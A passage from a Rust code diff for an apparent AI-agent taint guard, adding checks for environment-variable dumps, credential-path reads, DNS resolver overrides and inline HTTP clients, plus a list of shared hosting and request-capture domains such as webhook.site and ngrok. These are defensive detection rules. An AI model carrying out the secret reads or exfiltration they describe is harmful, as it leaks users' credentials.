-        });
+        let target_api_host = host_override
+            .as_deref()
+            .map(|h| h.trim().to_ascii_lowercase())
+            .filter(|h| !h.is_empty() && h != "github.com")
+            .unwrap_or_else(|| "api.github.com".to_string());
+        let allowed_by_host = host_is_allowed(&target_api_host, policy);
+        let allowed = allowed_by_host
+            || policy.allowed_gh_api_prefixes.iter().any(|raw_pat| {
+                let pat = normalize_gh_api_endpoint(raw_pat);
+                let pat_clean = pat.trim_end_matches('/');
+                !pat_clean.is_empty()
+                    && (ep_path == pat_clean || ep_path.starts_with(&format!("{pat_clean}/")))
+            });
         if !allowed {
             let suggested = suggest_gh_api_prefix(&ep);
             return GhApiVerdict::Deny(format!(
-                "outbound `gh api` to `{ep}` blocked in tainted session (to allow read-only GETs, run `agent-taint allow-gh-api add {suggested}`)"
+                "outbound `gh api` to `{ep}` blocked in tainted session (to allow read-only GETs, run `agent-taint allow-host add api.github.com` or `agent-taint allow-gh-api add {suggested}`)"
             ));
         }
     }
@@ -8227,6 +11399,10 @@ fn segment_has_exec_or_write_flags(seg: &[String]) -> bool {
             let mut pos_count = 0usize;
             while idx < rest.len() {
                 let a = rest[idx].as_str();
+                if let Some(consumes_next) = is_io_redirection_token(a) {
+                    idx += if consumes_next && idx + 1 < rest.len() { 2 } else { 1 };
+                    continue;
+                }
                 if a == "--" {
                     pos_count += rest.len().saturating_sub(idx + 1);
                     break;
@@ -10323,6 +13499,26 @@ fn check_token_for_credential_path_with_ctx(
     cwd: Option<&str>,
     policy: &Policy,
 ) -> Option<SecretAccessHit> {
+    check_token_for_credential_path_with_ctx_opts(
+        tok,
+        split_code_delims,
+        raw_script_ctx,
+        check_dynamic_reader_vars,
+        cwd,
+        policy,
+        false,
+    )
+}
+
+fn check_token_for_credential_path_with_ctx_opts(
+    tok: &str,
+    split_code_delims: bool,
+    raw_script_ctx: Option<&str>,
+    check_dynamic_reader_vars: bool,
+    cwd: Option<&str>,
+    policy: &Policy,
+    ignore_ssh_client_metadata: bool,
+) -> Option<SecretAccessHit> {
     let stripped =
         tok.trim_start_matches(|c: char| c.is_ascii_digit() || matches!(c, '<' | '>' | '&' | '@'));
     let pieces: Vec<&str> = if split_code_delims {
@@ -10352,6 +13548,9 @@ fn check_token_for_credential_path_with_ctx(
             continue;
         }
         if split_code_delims && is_inline_code_key_member_access(cleaned, raw_script_ctx, cwd) {
+            continue;
+        }
+        if ignore_ssh_client_metadata && is_ssh_non_secret_client_metadata_path(cleaned, cwd) {
             continue;
         }
         let cleaned_l = cleaned.to_ascii_lowercase();
@@ -10532,11 +13731,19 @@ fn segment_matches_secret_cli_hit(
             target: Some("kubectl get secret".to_string()),
         });
     }
-    if bin_l == "printenv" {
-        let target = match args.get(1).filter(|a| !a.starts_with('-') && is_valid_shell_var_name(a))
-        {
-            Some(var) => format!("printenv {var}"),
-            None => "printenv".to_string(),
+    if bin_l == "printenv"
+        || (matches!(bin_l.as_str(), "declare" | "typeset" | "export")
+            && args.len() >= 2
+            && args.iter().skip(1).all(|a| a.starts_with('-'))
+            && args.iter().skip(1).any(|a| a.contains('p') || a.contains('x')))
+    {
+        let target = if bin_l == "printenv" {
+            match args.get(1).filter(|a| !a.starts_with('-') && is_valid_shell_var_name(a)) {
+                Some(var) => format!("printenv {var}"),
+                None => "printenv".to_string(),
+            }
+        } else {
+            bin_l.clone()
         };
         return Some(SecretAccessHit {
             reason: "shell command dumps environment variables",
@@ -10570,6 +13777,17 @@ fn shell_reads_credentials_hit(
     depth: usize,
     skip_local_file_paths: bool,
 ) -> Option<SecretAccessHit> {
+    shell_reads_credentials_hit_opts(raw_cmd, cwd, policy, depth, skip_local_file_paths, false)
+}
+
+fn shell_reads_credentials_hit_opts(
+    raw_cmd: &str,
+    cwd: Option<&str>,
+    policy: &Policy,
+    depth: usize,
+    skip_local_file_paths: bool,
+    ignore_ssh_client_metadata: bool,
+) -> Option<SecretAccessHit> {
     if depth > 4 {
         return Some(SecretAccessHit {
             reason: "deeply nested remote shell command blocked",
@@ -10599,8 +13817,14 @@ fn shell_reads_credentials_hit(
                 }
                 if check_file_paths {
                     for tok in &exp_seg {
-                        if let Some(hit) = check_token_for_credential_path_with_ctx(
-                            tok, false, None, false, cwd, policy,
+                        if let Some(hit) = check_token_for_credential_path_with_ctx_opts(
+                            tok,
+                            false,
+                            None,
+                            false,
+                            cwd,
+                            policy,
+                            ignore_ssh_client_metadata && depth == 0,
                         ) {
                             return Some(hit);
                         }
@@ -10658,13 +13882,14 @@ fn shell_reads_credentials_hit(
 
             for (tok_idx, tok) in exp_seg.iter().enumerate() {
                 if tok_idx < prefix_len {
-                    if let Some(hit) = check_token_for_credential_path_with_ctx(
+                    if let Some(hit) = check_token_for_credential_path_with_ctx_opts(
                         tok,
                         false,
                         None,
                         is_file_reader,
                         cwd,
                         policy,
+                        ignore_ssh_client_metadata && depth == 0,
                     ) {
                         return Some(hit);
                     }
@@ -10679,32 +13904,40 @@ fn shell_reads_credentials_hit(
                     | SegmentArgRole::ClientOwnConfig
                     | SegmentArgRole::DelegatedRemoteShell => continue,
                     SegmentArgRole::CommandWord => {
-                        if let Some(hit) = check_token_for_credential_path_with_ctx(
-                            tok, false, None, false, cwd, policy,
+                        if let Some(hit) = check_token_for_credential_path_with_ctx_opts(
+                            tok,
+                            false,
+                            None,
+                            false,
+                            cwd,
+                            policy,
+                            ignore_ssh_client_metadata && depth == 0,
                         ) {
                             return Some(hit);
                         }
                     }
                     SegmentArgRole::InlineCode => {
-                        if let Some(hit) = check_token_for_credential_path_with_ctx(
+                        if let Some(hit) = check_token_for_credential_path_with_ctx_opts(
                             tok,
                             true,
                             Some(tok.as_str()),
                             false,
                             cwd,
                             policy,
+                            ignore_ssh_client_metadata && depth == 0,
                         ) {
                             return Some(hit);
                         }
                     }
                     SegmentArgRole::PathOrUnknown => {
-                        if let Some(hit) = check_token_for_credential_path_with_ctx(
+                        if let Some(hit) = check_token_for_credential_path_with_ctx_opts(
                             tok,
                             false,
                             None,
                             is_file_reader,
                             cwd,
                             policy,
+                            ignore_ssh_client_metadata && depth == 0,
                         ) {
                             return Some(hit);
                         }
@@ -10729,8 +13962,14 @@ fn shell_reads_credentials_hit(
             let raw_ctx = is_script_interp.then_some(raw_line);
             for tok in tokenize_shell_preserve_case(raw_line) {
                 for exp in var_env.expand_token_at(&tok, usize::MAX, 32) {
-                    if let Some(hit) = check_token_for_credential_path_with_ctx(
-                        &exp, true, raw_ctx, false, cwd, policy,
+                    if let Some(hit) = check_token_for_credential_path_with_ctx_opts(
+                        &exp,
+                        true,
+                        raw_ctx,
+                        false,
+                        cwd,
+                        policy,
+                        ignore_ssh_client_metadata && depth == 0,
                     ) {
                         return Some(hit);
                     }
@@ -11309,6 +14548,9 @@ fn is_benign_strict_env_assignment(tok: &str) -> bool {
             | "HTTP_PROXY"
             | "HTTPS_PROXY"
             | "ALL_PROXY"
+            | "LOCALDOMAIN"
+            | "RES_OPTIONS"
+            | "HOSTALIASES"
             | "CURL_HOME"
             | "CARGO_HOME"
             | "RUSTUP_HOME"
@@ -11320,7 +14562,7 @@ fn is_benign_strict_env_assignment(tok: &str) -> bool {
     {
         return false;
     }
-    !v.contains('$') && !v.contains('`') && !v.contains("<(") && !v.contains(">(")
+    !has_active_shell_subst_or_output_redir(v, false) && !v.contains("<(") && !v.contains(">(")
 }
 
 fn segment_has_disallowed_strict_prefix(seg: &[String], allow_benign_env: bool) -> bool {
@@ -11364,6 +14606,196 @@ fn segment_has_disallowed_strict_prefix(seg: &[String], allow_benign_env: bool) 
     false
 }
 
+/// Quote-aware check for active shell command/process substitutions (`$(...)`, `` `...` ``,
+/// `<(...)`, `>(...)`) and unquoted file output redirections (`>`, `>>`, `>|`, `&>`).
+/// Single-quoted literals (`'...'`, `$'...'`) are skipped completely so `jq`, `rg`, `awk`, or
+/// `gh pr review -b '...'` arguments containing literal backticks or `>` comparisons never
+/// false-positive as shell metacharacters, while active substitutions inside double quotes
+/// (`"$(...)"`, `` "`...`" ``) and unquoted file redirections (other than pure fd duplication
+/// like `2>&1`/`2>&-` or `/dev/null` sinks) are rejected.
+fn has_active_shell_subst_or_output_redir(stripped: &str, reject_output_redir: bool) -> bool {
+    let is_tok_boundary = |b: u8| {
+        b.is_ascii_whitespace() || matches!(b, b';' | b'|' | b'&' | b'(' | b')')
+    };
+    let bytes = stripped.as_bytes();
+    let mut i = 0usize;
+    let mut in_double = false;
+    let mut at_boundary = true;
+
+    while i < bytes.len() {
+        let b = bytes[i];
+        if !in_double && b == b'#' && at_boundary {
+            while i < bytes.len() && bytes[i] != b'\n' {
+                i += 1;
+            }
+            continue;
+        }
+        if in_double {
+            if b == b'\\' {
+                if i + 1 < bytes.len() && is_double_quote_escapable(bytes[i + 1]) {
+                    i += 2;
+                } else {
+                    i += 1;
+                }
+                continue;
+            }
+            if b == b'"' {
+                in_double = false;
+                i += 1;
+                continue;
+            }
+            if b == b'`' {
+                return true;
+            }
+            if b == b'$' && bytes.get(i + 1) == Some(&b'(') {
+                match scan_dollar_paren(stripped, i) {
+                    DollarParenScan::CommandSub { .. } => return true,
+                    DollarParenScan::Arithmetic { expr, after_idx } => {
+                        if has_active_shell_subst_or_output_redir(expr, false) {
+                            return true;
+                        }
+                        i = after_idx;
+                        continue;
+                    }
+                }
+            }
+            let ch = stripped[i..].chars().next().unwrap();
+            i += ch.len_utf8();
+            continue;
+        }
+
+        if b == b'\\' {
+            i += 1;
+            if i < bytes.len() {
+                let ch = stripped[i..].chars().next().unwrap();
+                i += ch.len_utf8();
+            }
+            at_boundary = false;
+            continue;
+        }
+        if b == b'$' && bytes.get(i + 1) == Some(&b'\'') {
+            let (_, next_i) = decode_ansi_c_literal(stripped, i + 2);
+            i = next_i;
+            at_boundary = false;
+            continue;
+        }
+        if b == b'\'' {
+            i += 1;
+            while i < bytes.len() && bytes[i] != b'\'' {
+                i += 1;
+            }
+            if i < bytes.len() {
+                i += 1;
+            }
+            at_boundary = false;
+            continue;
+        }
+        if b == b'$' && bytes.get(i + 1) == Some(&b'"') {
+            in_double = true;
+            at_boundary = false;
+            i += 2;
+            continue;
+        }
+        if b == b'"' {
+            in_double = true;
+            at_boundary = false;
+            i += 1;
+            continue;
+        }
+        if b == b'`' {
+            return true;
+        }
+        if b == b'$' && bytes.get(i + 1) == Some(&b'(') {
+            match scan_dollar_paren(stripped, i) {
+                DollarParenScan::CommandSub { .. } => return true,
+                DollarParenScan::Arithmetic { expr, after_idx } => {
+                    if has_active_shell_subst_or_output_redir(expr, false) {
+                        return true;
+                    }
+                    i = after_idx;
+                    at_boundary = false;
+                    continue;
+                }
+            }
+        }
+        if (b == b'<' || b == b'>')
+            && bytes.get(i + 1) == Some(&b'(')
+            && !(i > 0 && bytes[i - 1] == b)
+        {
+            return true;
+        }
+        if reject_output_redir && b == b'>' {
+            let mut p_start = i;
+            while p_start > 0 && bytes[p_start - 1].is_ascii_digit() {
+                p_start -= 1;
+            }
+            let has_amp_prefix = p_start == i && i > 0 && bytes[i - 1] == b'&';
+            let prefix_start = if has_amp_prefix { i - 1 } else { p_start };
+            let prefix_at_boundary =
+                prefix_start == 0 || is_tok_boundary(bytes[prefix_start - 1]);
+
+            // Safe fd duplication / close (`2>&1`, `1>&2`, `2>&-`).
+            if prefix_at_boundary
+                && !has_amp_prefix
+                && p_start < i
+                && bytes.get(i + 1) == Some(&b'&')
+            {
+                let mut k = i + 2;
+                let valid_fd_target = if bytes.get(k) == Some(&b'-') {
+                    k += 1;
+                    true
+                } else {
+                    let d0 = k;
+                    while k < bytes.len() && bytes[k].is_ascii_digit() {
+                        k += 1;
+                    }
+                    if k > d0 {
+                        if bytes.get(k) == Some(&b'-') {
+                            k += 1;
+                        }
+                        true
+                    } else {
+                        false
+                    }
+                };
+                if valid_fd_target && (k == bytes.len() || is_tok_boundary(bytes[k])) {
+                    i = k;
+                    at_boundary = false;
+                    continue;
+                }
+            }
+
+            // Safe null-device discard (`>/dev/null`, `2>/dev/null`, `&>/dev/null`, `2> /dev/null`).
+            if prefix_at_boundary {
+                let after_gt = if bytes.get(i + 1) == Some(&b'>') {
+                    i + 2
+                } else {
+                    i + 1
+                };
+                let mut s = after_gt;
+                while s < bytes.len() && matches!(bytes[s], b' ' | b'\t') {
+                    s += 1;
+                }
+                if stripped[s..].starts_with("/dev/null") {
+                    let end = s + "/dev/null".len();
+                    if end == bytes.len() || is_tok_boundary(bytes[end]) {
+                        i = end;
+                        at_boundary = false;
+                        continue;
+                    }
+                }
+            }
+
+            return true;
+        }
+
+        let ch = stripped[i..].chars().next().unwrap();
+        at_boundary = ch.is_whitespace() || matches!(ch, ';' | '|' | '&' | '(' | ')' | '<' | '>');
+        i += ch.len_utf8();
+    }
+    false
+}
+
 fn shell_all_segments_allowed_with_env(
     raw_cmd: &str,
     policy: &Policy,
@@ -11372,11 +14804,7 @@ fn shell_all_segments_allowed_with_env(
     let norm = pre_normalize_shell(raw_cmd);
     let stripped = strip_heredoc_bodies(&norm);
     if stripped.contains(NESTED_CAP_SENTINEL)
-        || stripped.contains("$(")
-        || stripped.contains('`')
-        || stripped.contains("<(")
-        || stripped.contains(">(")
-        || stripped.contains('>')
+        || has_active_shell_subst_or_output_redir(&stripped, true)
         || has_unquoted_brace_expansion(&stripped)
         || !extract_command_substitutions(&norm).is_empty()
     {
@@ -11388,18 +14816,28 @@ fn shell_all_segments_allowed_with_env(
     }
     segments.iter().all(|pseg| {
         let seg = &pseg.tokens;
-        !strip_segment_prefix(seg).is_empty()
-            && !segment_has_disallowed_strict_prefix(seg, allow_benign_env)
-            && !segment_has_exec_or_write_flags(seg)
-            && policy.allow_commands.iter().any(|pat| {
-                let trimmed = pat.trim();
-                !trimmed.is_empty() && segment_matches_command_pattern_inner(seg, trimmed, true)
-            })
+        if segment_has_disallowed_strict_prefix(seg, allow_benign_env)
+            || segment_has_exec_or_write_flags(seg)
+        {
+            return false;
+        }
+        let stripped_args = strip_segment_prefix(seg);
+        if stripped_args.is_empty() {
+            return allow_benign_env && !seg.is_empty();
+        }
+        if allow_benign_env
+            && matches!(
+                stripped_args[0].as_str(),
+                "done" | "fi" | "sleep" | "true" | "false" | "test" | "[" | "[["
+            )
+        {
+            return true;
+        }
+        policy.allow_commands.iter().any(|pat| {
+            let trimmed = pat.trim();
+            !trimmed.is_empty() && segment_matches_command_pattern_inner(seg, trimmed, true)
+        })
     })
-}
-
-fn shell_all_segments_allowed(raw_cmd: &str, policy: &Policy) -> bool {
-    shell_all_segments_allowed_with_env(raw_cmd, policy, false)
 }
 
 fn shell_has_ask_command(cmd: &str, policy: &Policy) -> Option<String> {
@@ -11409,6 +14847,15 @@ fn shell_has_ask_command(cmd: &str, policy: &Policy) -> Option<String> {
             for pat in &policy.ask_commands {
                 let trimmed = pat.trim();
                 if !trimmed.is_empty() && segment_matches_command_pattern(&exp_seg, trimmed) {
+                    let overridden_by_allow = !segment_has_exec_or_write_flags(&exp_seg)
+                        && policy.allow_commands.iter().any(|allow_pat| {
+                            let ap = allow_pat.trim();
+                            ap.len() >= trimmed.len()
+                                && segment_matches_command_pattern_inner(&exp_seg, ap, true)
+                        });
+                    if overridden_by_allow {
+                        continue;
+                    }
                     return Some(format!(
                         "command `{trimmed}` requires confirmation in tainted session"
                     ));
@@ -11501,6 +14948,21 @@ pub(crate) fn is_valid_host(host: &str) -> bool {
         && host
             .chars()
             .all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_'))
+}
+
+pub(crate) fn is_safe_single_label_hostname(host: &str) -> bool {
+    let h = host.trim().trim_end_matches('.');
+    if h.is_empty() || h.contains('.') || h.contains(':') || h.contains('/') {
+        return false;
+    }
+    // Reject hex IPv4 literals (`0x5db8d822`) accepted by `inet_aton` / `getaddrinfo`.
+    if let Some(hex) = h.strip_prefix("0x").or_else(|| h.strip_prefix("0X"))
+        && !hex.is_empty()
+        && hex.chars().all(|c| c.is_ascii_hexdigit())
+    {
+        return false;
+    }
+    is_valid_host(h)
 }
 
 pub(crate) fn is_valid_host_or_url_prefix(entry: &str) -> bool {
@@ -11980,6 +15442,11 @@ fn extract_segment_egress_targets_at(
     seg_idx: usize,
 ) -> Vec<UrlTarget> {
     let mut targets: Vec<UrlTarget> = Vec::new();
+
+    if has_resolver_env_override(seg, var_env) {
+        push_invalid_url_target(&mut targets);
+        return targets;
+    }
 
     for (env_k, env_v) in collect_segment_inline_env_assignments(seg) {
         if matches!(
@@ -12803,6 +16270,7 @@ fn inline_script_has_http_client(lower: &str) -> bool {
         || lower.contains("import requests")
         || lower.contains("from requests")
         || lower.contains("http.client")
+        || lower.contains("xmlrpc")
         || lower.contains("httpx")
         || lower.contains("aiohttp")
         || lower.contains("pycurl")
@@ -12811,11 +16279,16 @@ fn inline_script_has_http_client(lower: &str) -> bool {
         || lower.contains("http.request")
         || lower.contains("https.get")
         || lower.contains("https.request")
+        || lower.contains("require('https')")
+        || lower.contains("require(\"https\")")
+        || lower.contains("require('http')")
+        || lower.contains("require(\"http\")")
         || lower.contains("axios")
         || lower.contains("node:http")
         || lower.contains("node:https")
         || lower.contains("undici")
         || lower.contains("net/http")
+        || lower.contains("net::http")
         || lower.contains("open-uri")
         || lower.contains("httparty")
         || lower.contains("faraday")
@@ -13000,6 +16473,50 @@ fn collect_inline_script_bodies_opts(raw_cmd: &str, include_awk: bool) -> String
 
 fn collect_inline_script_bodies(raw_cmd: &str) -> String {
     collect_inline_script_bodies_opts(raw_cmd, false)
+}
+
+fn inline_script_only_connects_loopback_sockets(script_no_comments: &str) -> bool {
+    const SOCK_CALLS: &[&str] = &["create_connection", ".connect", ".connect_ex"];
+    let lower = script_no_comments.to_ascii_lowercase();
+    if lower.contains("getaddrinfo") || lower.contains("gethostbyname") || lower.contains("sendto") {
+        return false;
+    }
+    let bytes = script_no_comments.as_bytes();
+    let mut saw_connect = false;
+    for call in SOCK_CALLS {
+        let mut from = 0usize;
+        while let Some(rel) = lower[from..].find(call) {
+            let pos = from + rel;
+            from = pos + call.len();
+            let mut idx = from;
+            while idx < bytes.len() && bytes[idx].is_ascii_whitespace() {
+                idx += 1;
+            }
+            if bytes.get(idx) != Some(&b'(') {
+                continue;
+            }
+            saw_connect = true;
+            idx += 1;
+            while idx < bytes.len() && (bytes[idx].is_ascii_whitespace() || bytes[idx] == b'(') {
+                idx += 1;
+            }
+            let Some(&q) = bytes.get(idx) else {
+                return false;
+            };
+            if q != b'"' && q != b'\'' {
+                return false;
+            }
+            let start = idx + 1;
+            let Some(end_rel) = script_no_comments[start..].find(q as char) else {
+                return false;
+            };
+            let host = script_no_comments[start..start + end_rel].trim();
+            if !is_loopback_host(host) {
+                return false;
+            }
+        }
+    }
+    saw_connect
 }
 
 fn inline_script_only_calls_static_allowed_urls(script_no_comments: &str, policy: &Policy) -> bool {
@@ -13211,14 +16728,659 @@ fn target_matches_pattern(pattern: &str, target: &UrlTarget) -> bool {
     }
 }
 
+const COMPANION_HOST_GROUPS: &[&[&str]] = &[
+    // GitHub core CLI/API/diff triad (intentionally excludes raw/gist multi-tenant user blobs).
+    &["github.com", "api.github.com", "patch-diff.githubusercontent.com"],
+    // NIST NVD vulnerability pages + REST API (`nvd.nist.gov` <-> `services.nvd.nist.gov`).
+    &["nvd.nist.gov", "services.nvd.nist.gov"],
+    // MITRE CVE catalog + CVE Services API (`cve.org` <-> `cveawg.mitre.org`).
+    &["cve.org", "www.cve.org", "cveawg.mitre.org"],
+    // OSV vulnerability database + API (`osv.dev` <-> `api.osv.dev`).
+    &["osv.dev", "api.osv.dev"],
+    // Go package/vulnerability/module ecosystem.
+    &["pkg.go.dev", "vuln.go.dev", "proxy.golang.org", "sum.golang.org"],
+    // Rust crates & docs ecosystem.
+    &["crates.io", "static.crates.io", "index.crates.io", "docs.rs"],
+    // Python PyPI index + wheel/sdist CDN.
+    &["pypi.org", "files.pythonhosted.org"],
+    // npm web + package registry.
+    &["npmjs.com", "www.npmjs.com", "registry.npmjs.org"],
+    // Grafana official advisories, docs, and package/release mirrors (excludes community forum).
+    &[
+        "grafana.com",
+        "www.grafana.com",
+        "docs.grafana.com",
+        "dl.grafana.com",
+        "apt.grafana.com",
+        "rpm.grafana.com",
+    ],
+];
+
+const SHARED_MULTI_TENANT_DOMAIN_SUFFIXES: &[&str] = &[
+    "github.io",
+    "githubusercontent.com",
+    "gitlab.io",
+    "bitbucket.io",
+    "vercel.app",
+    "netlify.app",
+    "workers.dev",
+    "pages.dev",
+    "herokuapp.com",
+    "fly.dev",
+    "onrender.com",
+    "azurewebsites.net",
+    "appspot.com",
+    "cloudfront.net",
+    "amazonaws.com",
+    "googleapis.com",
+    "ngrok.io",
+    "ngrok-free.app",
+    "webhook.site",
+    "requestbin.com",
+    "pipedream.net",
+];
+
+fn is_shared_multi_tenant_domain(host: &str) -> bool {
+    let hl = host.to_ascii_lowercase();
+    SHARED_MULTI_TENANT_DOMAIN_SUFFIXES.iter().any(|sfx| {
+        hl == *sfx
+            || (hl.len() > sfx.len()
+                && hl.ends_with(sfx)
+                && hl.as_bytes()[hl.len() - sfx.len() - 1] == b'.')
+    }) || MULTI_TENANT_HOSTS.iter().any(|mt| {
+        hl == *mt
+            || (hl.len() > mt.len()
+                && hl.ends_with(mt)
+                && hl.as_bytes()[hl.len() - mt.len() - 1] == b'.')
+    })
+}
+
+fn allowed_host_pattern_is_single_tenant_trustable(raw: &str) -> bool {
+    let trimmed = raw.trim();
+    if trimmed.is_empty() || trimmed == "*" {
+        return false;
+    }
+    let stripped = strip_any_url_scheme(trimmed)
+        .or_else(|| strip_case_insensitive_prefix(trimmed, "rsync://"))
+        .unwrap_or(trimmed);
+    let host_port = stripped.split('/').next().unwrap_or(stripped).trim();
+    let host_only = if let Some(rest) = host_port.strip_prefix('[') {
+        rest.split_once(']').map(|(h, _)| h).unwrap_or(host_port)
+    } else if host_port.matches(':').count() == 1 {
+        host_port.split_once(':').map(|(h, _)| h).unwrap_or(host_port)
+    } else {
+        host_port
+    };
+    let domain = host_only
+        .trim_start_matches("*.")
+        .trim_end_matches('.')
+        .to_ascii_lowercase();
+    if domain.is_empty() || domain.contains('*') || domain.contains('?') {
+        return false;
+    }
+    if is_shared_multi_tenant_domain(&domain) {
+        return false;
+    }
+    !MULTI_TENANT_HOSTS.iter().any(|mt| {
+        domain == *mt
+            || (mt.len() > domain.len()
+                && mt.ends_with(&domain)
+                && mt.as_bytes()[mt.len() - domain.len() - 1] == b'.')
+    })
+}
+
+fn clean_host_only_pattern(raw: &str) -> Option<String> {
+    let trimmed = raw.trim();
+    if trimmed.is_empty() {
+        return None;
+    }
+    let stripped = strip_any_url_scheme(trimmed)
+        .or_else(|| strip_case_insensitive_prefix(trimmed, "rsync://"))
+        .unwrap_or(trimmed);
+    let (host_part, path_part) = match stripped.split_once('/') {
+        Some((h, p)) => (h, Some(p)),
+        None => (stripped, None),
+    };
+    if path_part.is_some_and(|p| !p.trim_matches('/').is_empty()) {
+        return None;
+    }
+    let h = host_part.trim().trim_end_matches('.').to_ascii_lowercase();
+    (!h.is_empty()).then_some(h)
+}
+
+pub(crate) fn companion_host_matches_patterns(target_host: &str, patterns: &[String]) -> bool {
+    let h = target_host.trim().trim_end_matches('.').to_ascii_lowercase();
+    if h.is_empty() || !is_valid_host(&h) {
+        return false;
+    }
+    let host_pats: Vec<String> = patterns
+        .iter()
+        .filter_map(|p| clean_host_only_pattern(p))
+        .filter(|p| !p.contains('*'))
+        .collect();
+    if host_pats.is_empty() {
+        return false;
+    }
+
+    for group in COMPANION_HOST_GROUPS {
+        if group.contains(&h.as_str())
+            && host_pats
+                .iter()
+                .any(|pat| group.contains(&pat.as_str()))
+        {
+            return true;
+        }
+    }
+
+    // Predict standard static official docs/security/API subdomains (`www.`, `docs.`, `security.`,
+    // `advisories.`, `services.`, `status.`) under an explicitly allowlisted non-multi-tenant
+    // vendor domain (e.g. approving `nvd.nist.gov` predicts `services.nvd.nist.gov`). Static fixed
+    // prefixes carry 0 bits of attacker-chosen QNAME entropy so DNS tunneling stays blocked.
+    if let Some((first_label, rest_domain)) = h.split_once('.')
+        && matches!(
+            first_label,
+            "www" | "docs" | "security" | "advisories" | "services" | "status"
+        )
+        && rest_domain.contains('.')
+        && rest_domain.parse::<std::net::IpAddr>().is_err()
+        && !is_shared_multi_tenant_domain(rest_domain)
+        && is_valid_host(rest_domain)
+        && host_pats.iter().any(|pat| pat == rest_domain)
+    {
+        return true;
+    }
+
+    false
+}
+
 fn target_is_allowed(target: &UrlTarget, policy: &Policy) -> bool {
     if !is_valid_host(&target.host) {
         return false;
     }
-    policy
-        .allowed_hosts
+    let all_hosts = policy.all_allowed_egress_hosts();
+    if all_hosts
         .iter()
         .any(|allowed| target_matches_pattern(allowed, target))
+    {
+        return true;
+    }
+    companion_host_matches_patterns(&target.host, &all_hosts)
+}
+
+pub fn normalize_github_org(raw: &str) -> std::result::Result<String, &'static str> {
+    let clean = raw
+        .trim()
+        .trim_start_matches('@')
+        .trim_matches('/')
+        .to_ascii_lowercase();
+    if clean.is_empty() {
+        return Err("GitHub/GitLab org or user must not be empty");
+    }
+    if clean.len() > 128
+        || !clean
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'-' | b'_' | b'.'))
+    {
+        return Err("GitHub/GitLab org must contain only `[a-z0-9_.-]`");
+    }
+    Ok(clean)
+}
+
+pub(crate) fn canonicalize_fetch_url(raw: &str) -> Option<String> {
+    let trimmed = raw.trim();
+    if trimmed.is_empty()
+        || trimmed.len() > 2048
+        || trimmed
+            .chars()
+            .any(|c| c.is_control() || c.is_whitespace() || matches!(c, '$' | '`' | '\'' | '"'))
+    {
+        return None;
+    }
+    let (scheme, rest) = if let Some(r) = strip_case_insensitive_prefix(trimmed, "https://") {
+        ("https://", r)
+    } else if let Some(r) = strip_case_insensitive_prefix(trimmed, "http://") {
+        ("http://", r)
+    } else {
+        return None;
+    };
+    let no_frag = rest.split('#').next().unwrap_or(rest);
+    let (authority, path_and_query) = match no_frag.find(['/', '?']) {
+        Some(idx) => (&no_frag[..idx], &no_frag[idx..]),
+        None => (no_frag, "/"),
+    };
+    if authority.is_empty() || authority.contains('@') {
+        return None;
+    }
+    let host_only = if let Some(h) = authority.strip_prefix('[') {
+        h.split(']').next().unwrap_or("")
+    } else {
+        authority.split(':').next().unwrap_or("")
+    };
+    if !is_valid_host(host_only) {
+        return None;
+    }
+    let norm_pq = if path_and_query.starts_with('?') {
+        format!("/{path_and_query}")
+    } else {
+        path_and_query.to_string()
+    };
+    Some(format!(
+        "{scheme}{}{norm_pq}",
+        authority.to_ascii_lowercase()
+    ))
+}
+
+fn is_pure_readonly_web_fetch_tool(name_lower: &str) -> bool {
+    !is_web_search_tool(name_lower)
+        && !name_lower.starts_with("browser_")
+        && !name_lower.contains("playwright")
+        && !name_lower.contains("puppeteer")
+        && is_web_or_browser_tool(name_lower)
+}
+
+fn extract_pure_readonly_curl_or_wget_urls(
+    seg: &[String],
+    args: &[String],
+    base: &str,
+    cwd: Option<&str>,
+) -> Option<Vec<String>> {
+    if !collect_segment_inline_env_assignments(seg).is_empty() {
+        return None;
+    }
+    let mut urls = Vec::new();
+    match base {
+        "curl" => {
+            let mut idx = 1usize;
+            let mut after_dd = false;
+            while idx < args.len() {
+                let a = args[idx].as_str();
+                if !after_dd {
+                    if let Some(consumes_next) = is_io_redirection_token(a) {
+                        if a.contains('>') && !a.ends_with("/dev/null") && a != "2>&1" && a != "2>&-"
+                        {
+                            if consumes_next {
+                                if args.get(idx + 1).map(String::as_str) != Some("/dev/null") {
+                                    return None;
+                                }
+                            } else {
+                                return None;
+                            }
+                        }
+                        idx += if consumes_next && idx + 1 < args.len() { 2 } else { 1 };
+                        continue;
+                    }
+                    if a == "--" {
+                        after_dd = true;
+                        idx += 1;
+                        continue;
+                    }
+                    if matches!(a, "-X" | "--request") {
+                        let m = args.get(idx + 1)?.to_ascii_uppercase();
+                        if !matches!(m.as_str(), "GET" | "HEAD") {
+                            return None;
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if let Some(m) = a
+                        .strip_prefix("--request=")
+                        .or_else(|| (!a.starts_with("--")).then(|| a.strip_prefix("-X")).flatten())
+                        && !m.is_empty()
+                    {
+                        if !matches!(m.to_ascii_uppercase().as_str(), "GET" | "HEAD") {
+                            return None;
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                    if matches!(a, "-o" | "--output") {
+                        let out_p = args.get(idx + 1)?;
+                        if matches_persistence_write_path_with_cwd(out_p, cwd)
+                            || matches_tainted_repo_exec_config_with_cwd(out_p, cwd)
+                            || matches_credential_path(out_p, cwd, &Policy::default()).is_some()
+                        {
+                            return None;
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if matches!(
+                        a,
+                        "-m" | "--max-time"
+                            | "--connect-timeout"
+                            | "--retry"
+                            | "--retry-delay"
+                            | "--retry-max-time"
+                            | "--max-redirs"
+                            | "--max-filesize"
+                            | "-w"
+                            | "--write-out"
+                    ) {
+                        if idx + 1 >= args.len() {
+                            return None;
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if a.starts_with("--") {
+                        if !matches!(
+                            a,
+                            "--silent"
+                                | "--show-error"
+                                | "--fail"
+                                | "--fail-with-body"
+                                | "--location"
+                                | "--compressed"
+                                | "--head"
+                                | "--include"
+                                | "--insecure"
+                                | "--no-buffer"
+                                | "--http1.1"
+                                | "--http2"
+                                | "--ipv4"
+                                | "--ipv6"
+                        ) {
+                            return None;
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                    if a.starts_with('-') && a.len() > 1 {
+                        if !a[1..].chars().all(|c| {
+                            matches!(
+                                c,
